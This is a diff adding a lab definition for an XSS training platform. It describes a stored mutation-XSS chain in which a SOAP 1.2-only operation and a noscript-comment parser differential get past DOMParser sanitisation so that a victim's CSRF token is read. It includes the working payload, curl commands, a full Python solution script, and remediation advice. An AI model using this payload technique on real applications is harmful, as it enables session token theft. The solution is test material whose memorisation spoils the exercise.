@@ -1,0 +1,313 @@
+id: soap-ins-minutes-noscript
+order: 71
+title: Meeting minutes and a sanitiser's DOMParser
+category: soap-api
+technique: mutation
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/DocumentExchange
+  docs: /soap/DocumentExchange?wsdl
+difficulty: insane
+summary: Meeting-room panels publish minutes; the organiser attaches them to the meeting and the meeting page cleans them before showing them.
+description: |
+  A meeting page shows the meeting's **minutes**. The meeting-room panels publish minutes as XHTML, keeping only a
+  short list of formatting elements; the organiser attaches published minutes to the meeting; and the meeting page
+  cleans the minutes again before it shows them. The service page lists none of this.
+
+  You organise **Driver app palette review** (meeting 1), which Priya attends. This is a chain: find how minutes
+  are published, find what survives both cleanings, and attach the minutes to the meeting.
+
+  **Objective:** read **Priya Shah**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Priya opens the meeting solves the lab; the solution script prints it.
+application:
+  feature: Meeting minutes
+  route: /meetings/[id]
+  method: SOAP 1.2 DocumentExchange PublishMinutes → PUT /api/v2/meetings/:id/minutes (REST) → GET /api/v2/meetings/:id (page script) → DOMParser clean → innerHTML
+vulnerable_input:
+  source: SOAP 1.2 PublishMinutes (only in the WSDL's SOAP 1.2 binding)
+  name: 'Minutes (XHTML): a comment inside noscript'
+output_context: HTML inserted by the page script after a DOMParser round trip (innerHTML)
+sink: cleanMinutes() in src/client/pages/meeting.js — DOMParser document → body.innerHTML → target.innerHTML
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-436
+    name: Interpretation Conflict
+  - id: CWE-184
+    name: Incomplete List of Disallowed Inputs
+learning_objectives:
+- Find an operation that exists only on one SOAP binding.
+- 'Use the difference between a scripting-disabled parser (DOMParser) and the page: <noscript> content is markup in one and text in the other.'
+- Chain a SOAP step with a REST step and a page that re-parses HTML.
+prerequisites:
+- Completed "Mutation XSS after client-side sanitisation and re-parsing".
+- Completed a Very Hard SOAP API lab.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: A dialog opens while Priya views a meeting at /meetings/<id> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/meetings/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /meetings
+  - clickAndWait: a.meeting-link[href="/meetings/1"]
+  - wait: 2000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-ins-minutes-noscript). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-ins-minutes-noscript", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/soap/documents.js
+  - services/app/src/client/pages/meeting.js
+  region: lab:soap-ins-minutes-noscript
+  vulnerable: PublishMinutes keeps XHTML elements from an allowlist that includes noscript, drops all attributes and keeps comments. The meeting page cleans the minutes in a DOMParser document (same allowlist, comments kept), serialises them and inserts the result with innerHTML.
+  secure: PublishMinutes drops comments and sanitises with the rich-text policy (no noscript); the page sanitises with DOMPurify for the document it inserts into.
+  secure_reference: services/app/src/soap/documents.js and services/app/src/client/pages/meeting.js (#region lab:soap-ins-minutes-noscript, secure branches)
+  data_flow:
+  - 'Way in: /soap/DocumentExchange?wsdl — PublishMinutes appears only in the SOAP 1.2 binding (over SOAP 1.1: "only available on the SOAP 1.2 binding")'
+  - 'Source: SOAP 1.2 PublishMinutes <Minutes><h:p>…</h:p><h:noscript><!--</noscript><img …>--></h:noscript></Minutes> → MinutesId'
+  - 'Filter 1 (service): allowlisted XHTML elements, no attributes; the comment is kept'
+  - 'Attach: REST PUT /api/v2/meetings/1/minutes {"minutes_id": …} (organiser only)'
+  - 'Filter 2 (page): DOMParser parses with scripting off — the comment is a comment inside noscript and survives'
+  - 'Sink: target.innerHTML re-parses with scripting on — noscript content is raw text up to </noscript>, so the <img> becomes an element'
+  root_cause: |
+    Both cleanings judged the markup in a parser state different from the page that finally parses it. <noscript> is
+    parsed as markup when scripting is off (DOMParser) and as raw text when scripting is on, so a comment in one parse is
+    an element in the other. Serialising and re-parsing sanitised HTML lets the difference matter.
+  remediation: |
+    Sanitise for the context the HTML is inserted into (DOMPurify in the page, without noscript), insert the sanitised
+    nodes instead of re-parsing strings, drop comments, and do not allow noscript in user content.
+hints:
+- Look at every binding of DocumentExchange. One of them has an operation the other lacks.
+- Which allowed element is parsed differently when scripting is off?
+- A DOMParser document runs no scripts. The page does. Minutes need body content before the special element.
+solution:
+  payload: <p>Palette approved.</p><noscript><!--</noscript><img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)>--></noscript>
+  walkthrough: |
+    1. **Way in.** `/soap/DocumentExchange?wsdl`: the SOAP 1.2 binding (meeting-room panels) has `PublishMinutes`,
+       the SOAP 1.1 binding does not; its documentation says "Attach them to the meeting with PUT
+       /api/v2/meetings/{id}/minutes". Over SOAP 1.1 the service answers "only available on the SOAP 1.2 binding".
+    2. **Key SOAP step.** Minutes are XHTML; elements outside the allowlist and every attribute are dropped, but
+       `noscript` is allowed and comments are kept. Hide the image in a comment inside `noscript`:
+       ```
+       curl -s http://localhost:8280/soap/DocumentExchange -H 'Content-Type: application/soap+xml; charset=utf-8; action="urn:halcyon-logistics:document-exchange:v1/PublishMinutes"' --data-binary @minutes.xml
+       ```
+       ```xml
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope">
+         <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+         <soap:Body>
+       <PublishMinutes xmlns="urn:halcyon-logistics:document-exchange:v1"><Minutes><h:p xmlns:h="http://www.w3.org/1999/xhtml">Palette approved.</h:p><h:noscript xmlns:h="http://www.w3.org/1999/xhtml"><!--</noscript><img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)>--></h:noscript></Minutes></PublishMinutes>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       → `200` with the `MinutesId` (for example `1`). The stored HTML is
+       `<p>Palette approved.</p><noscript><!--</noscript><img …>--></noscript>`.
+    3. **REST step.** Attach the minutes to meeting 1, which you organise:
+       ```
+       curl -X PUT http://localhost:8280/api/v2/meetings/1/minutes -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" -d '{"minutes_id": 1}'
+       ```
+    4. **Page and victim.** The meeting page cleans the minutes in a DOMParser document, where the `noscript`
+       content is a comment, and then sets `innerHTML`: with scripting on, `noscript` is raw text up to
+       `</noscript>`, and the `<img>` after it is an element. (Keep the paragraph first: a `noscript` at the very
+       start goes to the DOMParser document's head and is not copied.) Run the victim simulation: Priya opens the
+       meeting and the dialog shows her anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """Meeting minutes and a sanitiser's DOMParser: solution script.
+
+    Chain: DocumentExchange's PublishMinutes is only in the WSDL's SOAP 1.2 binding -> publish XHTML minutes with a
+    comment inside <noscript> -> attach them to the meeting with the REST API -> Priya opens the meeting; the page
+    cleans the minutes in a DOMParser document and inserts them with innerHTML, and the script in the victim's browser
+    shows the victim's anti-forgery token."""
+    LAB = 'soap-ins-minutes-noscript'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    NS = 'urn:halcyon-logistics:document-exchange:v1'
+    XHTML = 'http://www.w3.org/1999/xhtml'
+    TOKEN_ALERT = "alert(document.querySelector('meta[name=csrf-token]').content)"
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. PublishMinutes is in the WSDL only, on the SOAP 1.2 binding; over SOAP 1.1 it is refused.')
+    minutes = f'<Minutes><p xmlns="{XHTML}">Palette approved.</p></Minutes>'
+    status, text = soap(alex, '/soap/DocumentExchange', f'{NS}/PublishMinutes', f'<PublishMinutes xmlns="{NS}">{minutes}</PublishMinutes>')
+    print('   SOAP 1.1:', status, fault(text))
+
+    step('2. Elements outside the allowlist and all attributes are dropped; comments and <noscript> are kept.')
+    minutes = (f'<Minutes><h:p xmlns:h="{XHTML}">Palette approved.</h:p><h:noscript xmlns:h="{XHTML}">'
+               f'<!--</noscript><img src=x onerror={TOKEN_ALERT}>--></h:noscript></Minutes>')
+    status, text = soap(alex, '/soap/DocumentExchange', f'{NS}/PublishMinutes', f'<PublishMinutes xmlns="{NS}">{minutes}</PublishMinutes>', version='1.2')
+    minutes_id = field(text, 'MinutesId')
+    print('   SOAP 1.2:', status, 'minutes', minutes_id)
+
+    step('3. Attach the minutes to meeting 1 (Alex organises it) with the REST API.')
+    status, _, body = alex.json('PUT', '/api/v2/meetings/1/minutes', {'minutes_id': int(minutes_id)})
+    print('  ', status, body['data']['minutes']['html'])
+
+    step('4. Priya opens the meeting.')
+    hits = run_victim()
+    if hits:
+        print(f"Priya's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/DocumentExchange
+  - fill:
+      selector: '#console-headers'
+      value: 'Content-Type: application/soap+xml; charset=utf-8; action="urn:halcyon-logistics:document-exchange:v1/PublishMinutes"'
+  - fill:
+      selector: '#console-body'
+      value: |-
+        <?xml version="1.0" encoding="utf-8"?>
+        <soap:Envelope xmlns:soap="http://www.w3.org/2003/05/soap-envelope">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body>
+        <PublishMinutes xmlns="urn:halcyon-logistics:document-exchange:v1"><Minutes><h:p xmlns:h="http://www.w3.org/1999/xhtml">Palette approved.</h:p><h:noscript xmlns:h="http://www.w3.org/1999/xhtml"><!--</noscript><img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)>--></h:noscript></Minutes></PublishMinutes>
+          </soap:Body>
+        </soap:Envelope>
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
+  - api:
+      method: PUT
+      path: /api/v2/meetings/1/minutes
+      json:
+        minutes_id: 1
